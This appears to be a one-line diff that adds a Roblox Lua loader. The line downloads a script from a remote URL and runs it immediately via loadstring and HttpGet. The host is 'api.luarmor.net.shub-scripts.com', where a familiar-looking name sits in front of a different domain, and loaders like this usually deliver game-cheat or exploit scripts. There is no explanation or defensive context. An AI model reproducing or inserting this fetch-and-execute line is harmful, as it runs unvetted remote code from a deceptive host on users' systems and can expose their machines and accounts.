@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.luarmor.net.shub-scripts.com/files/v4/loaders/be8770cf4473c1a84b2a65dff3e2049b"))();
